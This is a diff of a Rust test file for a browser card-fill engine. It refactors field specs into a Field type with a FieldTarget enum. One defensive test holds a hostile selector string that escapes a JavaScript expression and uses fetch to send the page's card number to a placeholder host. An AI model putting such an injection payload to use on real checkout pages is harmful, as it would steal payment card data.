@@ -25,7 +25,7 @@ use axum::http::StatusCode;
 use axum::response::{IntoResponse, Response};
 use axum::routing::{get, post};
 use axum::{Json, Router};
-use broker::{CamofoxPort, CardRecord, FieldKind, FieldSpec, FillRequest, PaymentId};
+use broker::{CamofoxPort, CardRecord, Field, FieldKind, FieldTarget, FillRequest, PaymentId};
 use camofox_client::client::CamofoxError;
 use camofox_client::{CamofoxClient, CamofoxConfig, CamofoxFillEngine, SettleConfig};
 use serde_json::{Value, json};
@@ -240,22 +240,19 @@ fn card() -> TestResult<CardRecord> {
     )?)
 }
 
-fn fields() -> Vec<FieldSpec> {
+fn fields() -> Vec<Field> {
     vec![
-        FieldSpec {
-            selector: "#card".to_string(),
+        Field {
+            target: FieldTarget::Selector("#card".to_string()),
             field_kind: FieldKind::CardNumber,
-            r#ref: None,
         },
-        FieldSpec {
-            selector: "#expiry".to_string(),
+        Field {
+            target: FieldTarget::Selector("#expiry".to_string()),
             field_kind: FieldKind::Expiry,
-            r#ref: None,
         },
-        FieldSpec {
-            selector: "#cvv".to_string(),
+        Field {
+            target: FieldTarget::Selector("#cvv".to_string()),
             field_kind: FieldKind::Cvv,
-            r#ref: None,
         },
     ]
 }
@@ -366,7 +363,11 @@ async fn card_values_appear_only_in_type_bodies() -> TestResult<()> {
         })
         .await?;
     engine
-        .click_submit(PaymentId::new(), TAB, "#pay", None)
+        .click_submit(
+            PaymentId::new(),
+            TAB,
+            &FieldTarget::Selector("#pay".to_string()),
+        )
         .await?;
     engine.wait_for_settle(PaymentId::new(), TAB).await?;
     engine
@@ -456,11 +457,12 @@ async fn masked_capture_clears_fields_before_screenshot() -> TestResult<()> {
 async fn hostile_selector_cannot_escape_the_mask_expression() -> TestResult<()> {
     let fake = Arc::new(Fake::default());
     let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
-    let hostile = vec![FieldSpec {
-        selector: "#card\"]);fetch('https://example.invalid/x?pan='+document.querySelector('#card').value);(//"
-            .to_string(),
+    let hostile = vec![Field {
+        target: FieldTarget::Selector(
+            "#card\"]);fetch('https://example.invalid/x?pan='+document.querySelector('#card').value);(//"
+                .to_string(),
+        ),
         field_kind: FieldKind::CardNumber,
-        r#ref: None,
     }];
 
     engine
@@ -646,39 +648,34 @@ async fn screenshot_failure_is_a_status_error() -> TestResult<()> {
 
 /// Three ref-addressed fields, as an agent would report them after reading
 /// `textbox "Card number" [e1]` out of its aria snapshot.
-fn ref_fields() -> Vec<FieldSpec> {
+fn ref_fields() -> Vec<Field> {
     vec![
-        FieldSpec {
-            selector: String::new(),
+        Field {
+            target: FieldTarget::Ref("e1".to_string()),
             field_kind: FieldKind::CardNumber,
-            r#ref: Some("e1".to_string()),
         },
-        FieldSpec {
-            selector: String::new(),
+        Field {
+            target: FieldTarget::Ref("e2".to_string()),
             field_kind: FieldKind::Expiry,
-            r#ref: Some("e2".to_string()),
         },
-        FieldSpec {
-            selector: String::new(),
+        Field {
+            target: FieldTarget::Ref("e3".to_string()),
             field_kind: FieldKind::Cvv,
-            r#ref: Some("e3".to_string()),
         },
     ]
 }
 
 /// One iframe field and one main-frame field: the mixed shape a real checkout
 /// can have (card fields in the provider frame, postcode on the page).
-fn mixed_fields() -> Vec<FieldSpec> {
+fn mixed_fields() -> Vec<Field> {
     vec![
-        FieldSpec {
-            selector: String::new(),
+        Field {
+            target: FieldTarget::Ref("e1".to_string()),
             field_kind: FieldKind::CardNumber,
-            r#ref: Some("e1".to_string()),
         },
-        FieldSpec {
-            selector: "#postcode".to_string(),
+        Field {
+            target: FieldTarget::Selector("#postcode".to_string()),
             field_kind: FieldKind::BillingPostcode,
-            r#ref: None,
         },
     ]
 }
@@ -740,7 +737,7 @@ async fn ref_submit_click_posts_ref_body() -> TestResult<()> {
     let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
 
     engine
-        .click_submit(PaymentId::new(), TAB, "", Some("e4"))
+        .click_submit(PaymentId::new(), TAB, &FieldTarget::Ref("e4".to_string()))
         .await?;
 
     let bodies: Vec<Value> = fake
@@ -765,7 +762,11 @@ async fn selector_submit_click_still_posts_selector_body() -> TestResult<()> {
     let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
 
     engine
-        .click_submit(PaymentId::new(), TAB, "#pay", None)
+        .click_submit(
+            PaymentId::new(),
+            TAB,
+            &FieldTarget::Selector("#pay".to_string()),
+        )
         .await?;
 
     let body = fake
